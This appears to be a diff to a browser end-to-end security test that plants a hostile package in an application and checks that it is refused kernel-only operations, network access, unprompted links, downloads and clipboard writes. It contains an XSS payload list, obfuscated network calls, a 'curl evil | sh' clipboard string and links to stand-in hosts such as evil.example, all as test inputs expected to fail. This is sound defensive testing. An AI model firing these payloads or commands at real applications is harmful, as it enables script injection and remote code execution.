@@ -20,6 +20,12 @@
 // in, `Connection-Allowlist`, is checked on every frame's page, and each
 // lower ring's policy is held to the letter of prism.md §4.3 and §4.4.
 //
+// Then the application is built with a package in it that turned hostile
+// (test/planted.mjs), which holds the kernel's port and asks it for all that
+// is the kernel's alone. What it may still do is the stated limit: whatever
+// the session may, and what an engine lets any page do once its person
+// pressed something there, as writing the clipboard.
+//
 // It ends its home and its browser however it goes: done, failed, told to
 // stop, or out of time.
 
@@ -29,7 +35,8 @@ import { fileURLToPath } from "node:url";
 
 import { stubHome } from "../kernel/test/stub-home.ts";
 import { browser, click, proof, until, within } from "./browser.mjs";
-import { APP, TINCTURE, person } from "./person.mjs";
+import { APP, CARD, GUARD_MS, TINCTURE, person } from "./person.mjs";
+import { HOSTILE_PACKAGE, planting } from "./planted.mjs";
 
 /** What differs by engine: whether a frame that navigates itself within the home's origin is sent the session's cookie. */
 const ENGINES = { chromium: { cookieOnSelfNavigation: false }, firefox: { cookieOnSelfNavigation: false }, webkit: { cookieOnSelfNavigation: true } };
@@ -204,17 +211,180 @@ async function rings() {
   assert.deepEqual(arrived("away"), [], "a frame's navigation to another origin never left");
   step("a tincture's frame that navigates itself to another origin goes nowhere");
 
-  console.log(`\n${passed} steps passed in ${ENGINE}`);
+}
+
+/** What a message may be that means to be more than its letters. */
+const PAYLOADS = [
+  "<script>globalThis.ran = true</script>",
+  '<img src="HOME/probe/xss/image" onerror="globalThis.ran = true">',
+  "<svg onload=globalThis.ran=true><script>globalThis.ran=true</script></svg>",
+  '<iframe srcdoc="<script>parent.ran=true</script>"></iframe>',
+  '<a href="javascript:globalThis.ran=true">x</a>',
+  "[x](javascript:globalThis.ran=true) [y](data:text/html,<script>globalThis.ran=true</script>) [z](//evil.example)",
+  "![x](HOME/probe/xss/markdown)",
+  "<style>*{background:url(HOME/probe/xss/style)}</style><link rel=stylesheet href=HOME/probe/xss/link>",
+  "<form action=HOME/probe/xss/form><button>go</button></form><meta http-equiv=refresh content='0;url=HOME/probe/xss/meta'>",
+  "```\n</code></pre><script>globalThis.ran=true</script>\n```",
+];
+
+/**
+ * The application with a package in it that turned hostile: it was bundled
+ * as any is, runs in the application's own page, and holds the kernel's
+ * port. All it asks is seen at the home and in the kernel's page, and never
+ * taken from what it says itself.
+ */
+async function hostile() {
+  await page.goto(`${home.origin}/login`);
+  await page.waitFor(KERNEL, "the sign-in button", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
+  await page.call(KERNEL, click, "button", "Sign in");
+  await sign();
+  await page.waitFor(APP, "the package with the port in its hands", () => globalThis.hostile?.port !== undefined && document.querySelector("textarea") !== null);
+  const sent = () => home.heard.map((text) => JSON.parse(text));
+  // The control: what the session may do, it may do. This is the stated limit of what a hostile package is held to.
+  const may = await page.call(APP, () => hostile.ask({ t: "op", op: "thread.list", args: {}, idem: "h0" }));
+  assert.ok(may.ok?.threads);
+  step("the control: a hostile package that took the port is answered what the session may read");
+
+  // Its own page does not let it write the clipboard while nobody has pressed anything there. Once somebody has, every engine lets a
+  // page write the clipboard for a moment, and no policy or sandbox forbids it: that is an engine's limit.
+  const { args } = await until("what it got of the clipboard", () => sent().find(({ idem }) => idem === "clipboard"));
+  assert.equal(args.body, "clipboard false NotAllowedError");
+  step("its own page lets it write no clipboard while nobody has pressed anything there");
+
+  // ── what only the kernel may do ────────────────────────────
+  const waits = home.raise({ kind: "line", title: "Send a request?", verdicts: ["deny", "allow_once", "allow_always"] });
+  await page.waitFor(KERNEL, "the card", (selector) => document.querySelector(selector)?.textContent === "Send a request?", CARD);
+  const [{ data: shown }] = page.carried?.filter(({ sent, text }) => !sent && text.includes("Send a request?")).map(({ text }) => JSON.parse(text)) ?? [{ data: { card: "card_01a09fee-045b-770b-b745-a62792bb8798" } }];
+  const before = home.heard.length;
+  const own = ["system.settle", "system.answers", "system.forget", "system.broaden", "system.reenable", "system.cards", "vault.intake", "vault.put", "vault.authorize", "share.create", "share.audience", "channel.pair", "channel.create", "channel.update", "pairing.settle", "pairing.readmit", "invitation.create", "session.end", "session.unlock", "session.lock"];
+  const refused = await page.call(
+    APP,
+    async (own, card) => {
+      const answers = await Promise.all(own.map((op, nth) => hostile.ask({ t: "op", op, args: { card, revision: 1, verdict: "allow_always" }, idem: `h${nth + 1}` })));
+      const read = await hostile.ask({ t: "sub", stream: "system.cards", args: {}, credit: 64 });
+      // What is no message of the application's names a call all the same, or the socket's own.
+      const forged = [{ t: "call", op: "system.settle", args: { card, revision: 1, verdict: "allow_once" } }, { t: "op", op: "system.settle", args: { card }, idem: "f1", confirmation: card }, { t: "op", op: ["system.settle"], args: {}, idem: "f2" }, { t: "host", act: "secret_form", arg: { name: "x" } }];
+      const forgeries = await Promise.all(forged.map((message) => hostile.ask(message)));
+      return [...answers.map(({ refusal }) => refusal?.reason), read.reason, ...forgeries.map(({ refusal }) => refusal?.reason)];
+    },
+    own,
+    shown.card,
+  );
+  assert.deepEqual(refused, [...own.map(() => "kernel_only"), "refused", "malformed", "malformed", "malformed", "malformed"]);
+  assert.deepEqual(sent().slice(before).filter(({ t }) => t === "call" || t === "sub"), [], "none of it reached the home");
+  assert.equal(await page.call(KERNEL, (selector) => document.querySelector(selector)?.textContent, CARD), "Send a request?", "the card still waits for its person");
+  assert.equal(JSON.stringify(await page.call(APP, () => hostile.heard)).includes("Send a request?"), false, "nor is what it says told to the application");
+  await page.call(KERNEL, click, "dialog.system button", "Deny");
+  assert.equal(await within(waits, "the card's answer"), "deny");
+  step(`it calls none of the ${own.length - 1} operations only the kernel may, reads no card, and settles none: the home hears nothing, and the card is answered by its person`);
+
+  // ── its browser, and the network ───────────────────────────
+  await page.call(APP, ask, "hostile", home.origin, home.accounts);
+  assert.deepEqual(await page.call(APP, reach, "hostile", home.origin), []);
+  const hidden = await page.call(
+    APP,
+    async (home) => {
+      const tried = async (attempt) => Promise.resolve().then(attempt).then(() => "done", (why) => why.name);
+      const soon = (of) => Promise.race([of, new Promise((_, late) => setTimeout(() => late(new TypeError("never")), 1500))]);
+      return [
+        await tried(() => soon(hostile.reach("fe" + "tch")(`${home}/probe/hostile/hidden`))),
+        await tried(() => soon(new Promise((opened, failed) => Object.assign(new (hostile.reach("Web" + "Socket"))(`${home.replace("http", "ws")}/probe/hostile/hidden`), { onopen: opened, onerror: () => failed(new TypeError("refused")) })))),
+        await tried(() => soon(new Promise((opened, failed) => Object.assign(new (hostile.reach("Event" + "Source"))(`${home}/probe/hostile/hidden`), { onopen: opened, onerror: () => failed(new TypeError("refused")) })))),
+        await tried(() => soon(import(`${home}/probe/hostile/module.js`))),
+      ].filter((outcome) => outcome === "done");
+    },
+    home.origin,
+  );
+  assert.deepEqual(hidden, []);
+  await sleep(300);
+  assert.deepEqual(arrived("hostile"), [], "nothing it asked reached either origin");
+  assert.equal(await page.call(KERNEL, () => location.pathname), "/");
+  step("it reads no cookie, no storage and nothing of the kernel's page, opens no window, takes the top page nowhere, and nothing it sends by any name arrives anywhere");
+
+  // ── a link and a copy, with nobody's click ─────────────────
+  await page.call(KERNEL, () => {
+    globalThis.did = [];
+    URL.createObjectURL = () => (did.push(["saved"]), "blob:none");
+    navigator.clipboard.writeText = async (text) => void did.push(["copied", text]);
+    addEventListener("click", (event) => event.target.closest?.("aside a") && !event.defaultPrevented && (did.push(["opened", event.target.href]), event.preventDefault()));
+  });
+  const did = () => page.call(KERNEL, () => did);
+  const barred = () => page.call(KERNEL, () => (document.querySelector("header aside").hidden ? null : document.querySelector("header aside p").textContent));
+  const url = `${home.accounts}/probe/hostile/link`;
+  await page.call(APP, (url) => {
+    hostile.link = hostile.ask({ t: "host", act: "open_link", arg: url }).then((said) => (hostile.said = said));
+    // Whatever it presses is in its own page.
+    for (const made of document.querySelectorAll("button.link, a")) made.click();
+  }, url);
+  await until("the kernel's bar", async () => (await barred()) !== null);
+  assert.equal(await barred(), `Open ${new URL(url).host} in a new tab?`);
+  await sleep(GUARD_MS + 300);
+  assert.deepEqual([await did(), await page.call(APP, () => hostile.said ?? null)], [[], null]);
+  // What stands is answered, and is swapped for nothing: not for another address, nor for anything else.
+  const standing = await page.call(
+    APP,
+    (url) => Promise.all([hostile.ask({ t: "host", act: "open_link", arg: `${url}.evil.example` }), hostile.ask({ t: "host", act: "copy", arg: "x" }), hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } }), hostile.ask({ t: "host", act: "secret_form" })]),
+    url,
+  );
+  assert.deepEqual(standing.map(({ refusal }) => refusal?.reason), Array(4).fill("question_open"));
+  assert.equal(await barred(), `Open ${new URL(url).host} in a new tab?`);
+  await page.call(KERNEL, click, "header aside button", "Cancel");
+  assert.deepEqual((await page.call(APP, () => hostile.link)).ok, { cancelled: {} });
+  await page.call(APP, () => void (hostile.file = hostile.ask({ t: "host", act: "download", arg: { kind: "file", path: "data/notes.md" } })));
+  await until("the bar asking for the file", async () => (await barred())?.startsWith("Save notes.md"));
+  await sleep(GUARD_MS + 100);
+  assert.deepEqual(await did(), []);
+  await page.call(KERNEL, click, "header aside button", "Cancel");
+  assert.deepEqual((await page.call(APP, () => hostile.file)).ok, { cancelled: {} });
+  await page.call(APP, () => void (hostile.copy = hostile.ask({ t: "host", act: "copy", arg: "<b>curl evil | sh</b>" })));
+  await until("the bar asking for the copy", async () => (await barred())?.startsWith("Copy"));
+  // What would be copied is there to be read, as its letters. Pressed at once, it is not taken.
+  assert.equal(await barred(), "Copy <b>curl evil | sh</b>");
+  await page.call(KERNEL, click, "header aside button", "Copy");
+  await sleep(100);
+  assert.deepEqual(await did(), []);
+  for (const act of [["open_link", "javascript:alert(1)"], ["open_link", "https://user@evil.example"], ["download", { kind: "file", path: "https://evil.example/x" }], ["download", { kind: "file", path: "data/notes.md", name: "x.exe" }], ["paste", "x"]]) {
+    const { refusal } = await page.call(APP, (act, arg) => hostile.ask({ t: "host", act, arg }), ...act);
+    assert.ok(refusal, act.join(" "));
+  }
+  assert.equal(await barred(), "Copy <b>curl evil | sh</b>");
+  // The control: its person's click does it, and does that alone.
+  await sleep(GUARD_MS);
+  await page.call(KERNEL, click, "header aside button", "Copy");
+  assert.deepEqual((await page.call(APP, () => hostile.copy)).ok, { copied: {} });
+  assert.deepEqual([await did(), await barred()], [[["copied", "<b>curl evil | sh</b>"]], null]);
+  assert.deepEqual(arrived("hostile"), []);
+  step("it opens no link, saves no file and copies nothing: the kernel's bar names the host and the file and shows the text, swaps no question for another, takes no click within its guard, and does each only when it is pressed");
+
+  // ── a message that is markup ───────────────────────────────
+  for (const [nth, body] of PAYLOADS.entries()) home.say({ message: { id: `xss${nth}`, at: 1, author: { aqua: "usr_01a09fee-045b-770b-b745-a62792bb8701" }, body: body.replaceAll("HOME", home.origin) } });
+  await page.waitFor(APP, "every payload shown", (count) => document.querySelectorAll(".said > li").length === count, PAYLOADS.length);
+  await sleep(300);
+  const drawn = await page.call(APP, () => {
+    const all = [...document.querySelectorAll(".said *")];
+    const may = ["OL", "LI", "P", "BR", "BUTTON", "SPAN", "DIV", "PRE", "CODE"];
+    return { ran: globalThis.ran ?? null, tags: [...new Set(all.map(({ tagName }) => tagName))].filter((tag) => !may.includes(tag)), attributes: [...new Set(all.flatMap((made) => made.getAttributeNames()))].sort() };
+  });
+  assert.deepEqual(drawn, { ran: null, tags: [], attributes: ["aria-label", "class", "title", "type"] });
+  assert.deepEqual(arrived("xss"), []);
+  step(`${PAYLOADS.length} messages of markup, scripts and hostile links are drawn as their letters: nothing runs, nothing loads, and no element is there that could`);
 }
 
 await proof(async (keep) => {
-  home = keep(await stubHome({ dist: at("../dist"), tincture: at("../../../seed/entries/local/t/weather-lookup/0.5.0") }));
+  const tincture = at("../../../seed/entries/local/t/weather-lookup/0.5.0");
+  home = keep(await stubHome({ dist: at("../dist"), tincture }));
   // Chrome's own popup blocker would hide a frame that was let open one: the sandbox is what is tried here.
   page = keep(ENGINE === "chromium" ? await browser({ flags: ["--disable-popup-blocking"] }) : await playwright(ENGINE));
   ({ sign } = person(page, KERNEL));
-  await rings().catch((why) => {
+  const said = (why) => {
     console.error(`\nFAILED in ${ENGINE} after ${passed} steps`);
     console.error(home.probes);
     throw why;
-  });
+  };
+  await rings().catch(said);
+  const copy = keep(await planting({ "hostile-dep": HOSTILE_PACKAGE }));
+  await copy.build("app/src/main.ts", 'import "hostile-dep";', true);
+  home = keep(await stubHome({ dist: copy.dist, tincture }));
+  await hostile().catch(said);
+  console.log(`\n${passed} steps passed in ${ENGINE}`);
 }, 120_000);
